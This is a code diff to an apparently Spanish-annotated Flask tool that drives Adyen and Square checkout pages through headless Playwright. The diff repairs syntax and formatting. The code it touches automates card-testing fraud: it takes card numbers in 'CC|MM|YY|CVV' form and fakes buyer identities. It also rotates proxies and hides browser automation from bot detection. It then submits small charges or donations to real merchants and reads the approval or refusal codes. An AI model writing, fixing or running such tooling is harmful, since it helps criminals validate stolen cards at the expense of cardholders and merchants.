@@ -1682,30 +1682,25 @@ async def _adyen_run_async(url: str, ccx: str, proxy_url=None):
         page = await context.new_page()
         adyen_result = {"resultCode": "", "reason": "", "redirectUrl": "", "thankyouUrl": ""}
 
-    async def handle_response(resp):
+        async def handle_response(resp):
             try:
                 u = resp.url
                 if "checkoutshopper" in u and ("/payments" in u or "/payments/details" in u):
                     body = await resp.text()
                     if "resultCode" in body:
                         m = re.search(r'"resultCode"\s*:\s*"([^"]+)"', body)
-                        if m: adyen_result["resultCode"] = m.group(1)
+                        if m:
+                            adyen_result["resultCode"] = m.group(1)
                         m2 = re.search(r'"refusalReason"\s*:\s*"([^"]+)"', body)
-                        if m2: adyen_result["reason"] = m2.group(1)
+                        if m2:
+                            adyen_result["reason"] = m2.group(1)
                         m3 = re.search(r'"redirectUrl"\s*:\s*"([^"]+)"', body)
-                        if m3: adyen_result["redirectUrl"] = m3.group(1)
-            except Exception:
-                pass
-            except Exception:
-                pass
-
-        
-            try:
-                asyncio.create_task(handle_response(r))
+                        if m3:
+                            adyen_result["redirectUrl"] = m3.group(1)
             except Exception:
                 pass
 
-     page.on("response", lambda r: asyncio.create_task(handle_response(r)))
+        page.on("response", lambda r: asyncio.create_task(handle_response(r)))
 
         try:
             await page.goto(url, wait_until="domcontentloaded", timeout=60000)
@@ -1772,7 +1767,7 @@ async def _adyen_run_async(url: str, ccx: str, proxy_url=None):
                 try:
                     btn = await page.wait_for_selector(sel, timeout=4000)
                     if btn:
-                        await btn.click(force=True
+                        await btn.click(force=True)
                         donate_clicked = True
                         break
                 except Exception:
@@ -1895,7 +1890,7 @@ def _sq_rand_identity():
     domains = ["gmail.com","yahoo.com","outlook.com","hotmail.com","icloud.com"]
     first = random.choice(firsts).capitalize()
     last = random.choice(lasts).capitalize()
-    tag = "".join(random.choices(string.digits, k=random.randint(2,5)))
+    tag = "".join(random.choices(string.digits, k=random.randint(2, 5)))
     email = f"{first.lower()}{last.lower()}{tag}@{random.choice(domains)}"
     phone = f"{random.randint(200,999)}{random.randint(200,999)}{random.randint(1000,9999)}"
     return first, last, email, phone
@@ -1945,15 +1940,19 @@ async def _sq_get_card_nonce(checkout_url, cc, mes, ano, cvv, first, last, email
     from playwright.async_api import async_playwright
     nonce = None
     error_msg = None
+
     async with async_playwright() as pw:
         launch_args = ["--disable-blink-features=AutomationControlled", "--no-sandbox", "--disable-gpu"]
         browser = await pw.chromium.launch(headless=True, args=launch_args)
+
         context_args = {
             "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
                           "(KHTML, like Gecko) Chrome/136.0.7103.93 Safari/537.36",
-            "viewport": {"width":1366,"height":768},
-            "locale": "en-US", "timezone_id": "America/New_York",
+            "viewport": {"width": 1366, "height": 768},
+            "locale": "en-US",
+            "timezone_id": "America/New_York",
         }
+
         if proxy:
             pw_proxy = _parse_proxy_for_playwright(proxy)
             if pw_proxy:
@@ -1961,123 +1960,166 @@ async def _sq_get_card_nonce(checkout_url, cc, mes, ano, cvv, first, last, email
             else:
                 await browser.close()
                 return None, "invalid proxy for playwright"
+
         context = await browser.new_context(**context_args)
         page = await context.new_page()
+
         await page.add_init_script("""
             Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
             Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
             Object.defineProperty(navigator, 'languages', {get: () => ['en-US','en']});
             window.chrome = {runtime: {}};
         """)
+
         async def on_response(response):
             nonlocal nonce
             if "card-nonce" in response.url and response.status == 200:
                 try:
                     data = await response.json()
-                    if data.get("card_nonce"):
+                    if isinstance(data, dict) and data.get("card_nonce"):
                         nonce = data["card_nonce"]
                 except Exception:
                     pass
+
         page.on("response", on_response)
+
         try:
             await page.goto(checkout_url, wait_until="networkidle", timeout=60000)
             await page.wait_for_timeout(4000)
+
             for sel in ['input[type="email"]', 'input[name="email"]', 'input[autocomplete="email"]']:
                 try:
                     loc = page.locator(sel).first
                     if await loc.count() > 0 and await loc.is_visible(timeout=1000):
-                        await loc.fill(email); break
+                        await loc.fill(email)
+                        break
                 except Exception:
                     pass
+
             for sel in ['input[type="tel"]', 'input[name="phone"]', 'input[autocomplete="tel"]']:
                 try:
                     loc = page.locator(sel).first
                     if await loc.count() > 0 and await loc.is_visible(timeout=1000):
-                        await loc.fill(phone); break
+                        await loc.fill(phone)
+                        break
                 except Exception:
                     pass
+
             for sel in ['input[name="postalCode"]', 'input[autocomplete="postal-code"]', 'input[name="zip"]']:
                 try:
                     loc = page.locator(sel).first
                     if await loc.count() > 0 and await loc.is_visible(timeout=1000):
-                        await loc.fill(zip_code); break
+                        await loc.fill(zip_code)
+                        break
                 except Exception:
                     pass
+
             try:
                 await page.wait_for_selector('iframe[src*="squarecdn.com"]', state="attached", timeout=15000)
             except Exception:
                 try:
-                    await page.wait_for_selector('iframe[name*="card"], iframe[title*="card"], iframe[title*="payment"]',
-                                                  state="attached", timeout=10000)
+                    await page.wait_for_selector(
+                        'iframe[name*="card"], iframe[title*="card"], iframe[title*="payment"]',
+                        state="attached", timeout=10000
+                    )
                 except Exception:
                     return None, "no square iframe found"
 
             outer = page.frame_locator('iframe[src*="squarecdn.com"]')
+
             for sel in ['input[autocomplete="cc-number"]', 'input[name="cardnumber"]',
                         'input[name="cardNumber"]', '#card-number']:
                 try:
                     loc = outer.locator(sel).first
                     if await loc.count() > 0:
-                        await loc.fill(cc); break
+                        await loc.fill(cc)
+                        break
                 except Exception:
                     pass
+
             for sel in ['input[autocomplete="cc-exp"]', 'input[name="exp-date"]',
                         'input[name="expiration"]', '#expiration-date']:
                 try:
                     loc = outer.locator(sel).first
                     if await loc.count() > 0:
-                        await loc.fill(f"{mes}/{ano[-2:]}"); break
+                        await loc.fill(f"{mes}/{ano[-2:]}")
+                        break
                 except Exception:
                     pass
+
             for sel in ['input[autocomplete="cc-csc"]', 'input[name="cvc"]',
                         'input[name="cvv"]', '#cvv']:
                 try:
                     loc = outer.locator(sel).first
                     if await loc.count() > 0:
-                        await loc.fill(cvv); break
+                        await loc.fill(cvv)
+                        break
                 except Exception:
                     pass
+
             await page.wait_for_timeout(1000)
+
             for sel in ['button:has-text("Pay")', 'button:has-text("Complete")', 'button[type="submit"]']:
                 try:
                     btn = page.locator(sel).first
                     if await btn.count() > 0 and await btn.is_visible(timeout=1000):
-                        await btn.click(); break
+                        await btn.click(force=True)
+                        break
                 except Exception:
                     continue
+
             await page.wait_for_timeout(5000)
+
         except Exception as e:
             error_msg = f"{type(e).__name__}: {str(e)[:200]}"
         finally:
             await browser.close()
+
     return nonce, error_msg
 
 
 def _sq_flow_sync(merchant_id, checkout_id, cc, mes, ano, cvv, amount=500, zip_code=None, proxy=None):
-    """Envuelve el flujo async en thread para Flask"""
+    """Envuelve el flujo async en un event loop aislado y devuelve SIEMPRE un dict."""
     holder = {}
+
     def _worker():
         try:
-            holder["data"] = _sq_flow_async(merchant_id, checkout_id, cc, mes, ano, cvv, amount, zip_code, proxy)
+            loop = asyncio.new_event_loop()
+            asyncio.set_event_loop(loop)
+            try:
+                holder["data"] = loop.run_until_complete(
+                    _sq_flow_async(merchant_id, checkout_id, cc, mes, ano, cvv, amount, zip_code, proxy)
+                )
+            finally:
+                loop.close()
         except Exception as e:
             holder["data"] = {"error": f"square flow exception: {e}", "proxy_dead": True}
+
     t = threading.Thread(target=_worker, daemon=True)
     t.start()
     t.join(timeout=180)
-    if not holder.get("data"):
-        return {"error": "square timeout (180s)", "proxy_dead": True}
-    return holder["data"]
+
+    data = holder.get("data")
+    if not isinstance(data, dict):
+        return {"error": "square timeout (180s) or invalid result", "proxy_dead": True}
+    return data
 
 
 async def _sq_flow_async(merchant_id, checkout_id, cc, mes, ano, cvv, amount=500, zip_code=None, proxy=None):
     import httpx
+
     first, last, email, phone = _sq_rand_identity()
     zip_code = zip_code or _sq_rand_zip()
+
     if not proxy:
         return {"error": "No proxy available for Square flow", "proxy_dead": False}
+
     checkout_url = f"https://checkout.square.site/merchant/{merchant_id}/checkout/{checkout_id}"
-    nonce, pw_err = await _sq_get_card_nonce(checkout_url, cc, mes, ano, cvv,
-                                                first, last, email, phone, zip_code, proxy=proxy)
+    nonce, pw_err = await _sq_get_card_nonce(
+        checkout_url, cc, mes, ano, cvv,
+        first, last, email, phone, zip_code, proxy=proxy
+    )
+
     if not nonce:
         return {"error": f"Playwright nonce failed: {pw_err or 'no nonce'}",
                 "step": 9, "proxy_dead": True}
@@ -2114,10 +2156,12 @@ async def _sq_flow_async(merchant_id, checkout_id, cc, mes, ano, cvv, amount=500
                 "oneTimePayment": True,
                 "itemCustomizations": [],
             }
+
             r1 = await client.post(s1_url, headers=_headers(), json=s1_body)
             if r1.status_code != 200:
                 return {"error": f"create order failed: {r1.status_code} {r1.text[:200]}",
                         "step": 1, "proxy_dead": True}
+
             order_data = r1.json()
             order_id = (order_data.get("order") or {}).get("id")
             location_id = (order_data.get("order") or {}).get("location_id", "")
@@ -2126,42 +2170,69 @@ async def _sq_flow_async(merchant_id, checkout_id, cc, mes, ano, cvv, amount=500
 
             await client.patch(
                 f"https://checkout.square.site/api/merchant/{merchant_id}/location/{location_id}/order/{order_id}",
-                headers=_headers(), json=s1_body)
+                headers=_headers(), json=s1_body
+            )
             await client.patch(
                 f"https://checkout.square.site/api/merchant/{merchant_id}/location/{location_id}/order/{order_id}/visited",
-                headers=_headers())
+                headers=_headers()
+            )
 
             cust_body = {
-                "given_name": first, "family_name": last, "email_address": email,
-                "phone_number": {"national_number": phone, "region_code": "US",
-                                 "country_code": "1", "formatted": ""},
+                "given_name": first,
+                "family_name": last,
+                "email_address": email,
+                "phone_number": {
+                    "national_number": phone,
+                    "region_code": "US",
+                    "country_code": "1",
+                    "formatted": ""
+                },
                 "shipping_address": {
-                    "first_name": first, "last_name": last, "full_name": f"{first} {last}",
-                    "phone": {"national_number": phone, "region_code": "US",
-                              "country_code": "1", "formatted": ""},
-                    "address_line_1": None, "address_line_2": None, "locality": None,
+                    "first_name": first,
+                    "last_name": last,
+                    "full_name": f"{first} {last}",
+                    "phone": {
+                        "national_number": phone,
+                        "region_code": "US",
+                        "country_code": "1",
+                        "formatted": ""
+                    },
+                    "address_line_1": None,
+                    "address_line_2": None,
+                    "locality": None,
                     "administrative_district_level_1": None,
-                    "postal_code": zip_code, "country": "US", "label": "Shipping",
+                    "postal_code": zip_code,
+                    "country": "US",
+                    "label": "Shipping",
                 },
             }
+
             await client.patch(
                 f"https://checkout.square.site/api/soc-platform/merchant/{merchant_id}"
                 f"/location/{location_id}/order/{order_id}/customer",
-                headers=_headers(), json=cust_body)
+                headers=_headers(), json=cust_body
+            )
 
             s4_body = {
-                "nonce": nonce, "buyer_postal_code": zip_code,
-                "create_stored_payment_method": False, "country": "US",
+                "nonce": nonce,
+                "buyer_postal_code": zip_code,
+                "create_stored_payment_method": False,
+                "country": "US",
             }
+
             r4 = await client.post(
                 f"https://checkout.square.site/api/soc-platform/merchant/{merchant_id}"
                 f"/location/{location_id}/order/{order_id}/checkout",
-                headers=_headers(), json=s4_body)
+                headers=_headers(), json=s4_body
+            )
+
             try:
                 pay_data = r4.json()
             except Exception:
                 pay_data = {"raw": r4.text[:500]}
+
             return {"status_code": r4.status_code, "data": pay_data}
+
     except Exception as e:
         return {"error": f"flow exception: {type(e).__name__}: {str(e)[:150]}",
                 "step": 0, "proxy_dead": True}
@@ -2173,29 +2244,46 @@ def run_square_checkout(url: str, cc_param: str, amount_param: str = "5",
     parts = cc_param.replace("/", "|").split("|")
     if len(parts) < 4:
         return {"status": "ERROR", "message": "format: CC|MM|YY|CVV"}
+
     cc, mes, ano, cvv = [p.strip() for p in parts[:4]]
     if len(ano) == 2:
         ano = "20" + ano
+
     try:
         amt = float(amount_param)
         amount = int(amt * 100)
     except ValueError:
         amount = 500
+
     try:
         merchant_id, checkout_id = _sq_parse_url(url)
     except ValueError as e:
         return {"status": "ERROR", "message": str(e)}
+
     proxy_used = proxy_param or _pick_proxy()
     if not proxy_used:
         return {"status": "ERROR", "message": "No proxy available"}
-    flow = _sq_flow_sync(merchant_id, checkout_id, cc, mes, ano, cvv,
-                          amount=amount, zip_code=zip_param, proxy=proxy_used)
+
+    flow = _sq_flow_sync(
+        merchant_id, checkout_id, cc, mes, ano, cvv,
+        amount=amount, zip_code=zip_param, proxy=proxy_used
+    )
+
     if flow.get("error"):
-        return {"status": "ERROR", "message": flow["error"],
-                "proxy_dead": flow.get("proxy_dead", False), "proxy": proxy_used}
+        return {
+            "status": "ERROR",
+            "message": flow["error"],
+            "proxy_dead": flow.get("proxy_dead", False),
+            "proxy": proxy_used
+        }
+
     status, response = _sq_parse_response(flow.get("data", {}))
-    return {"status": status, "response": response, "proxy": proxy_used,
-            "raw": flow.get("data", {})}
+    return {
+        "status": status,
+        "response": response,
+        "proxy": proxy_used,
+        "raw": flow.get("data", {})
+    }
 
 
 # ==================== API ENDPOINTS ====================
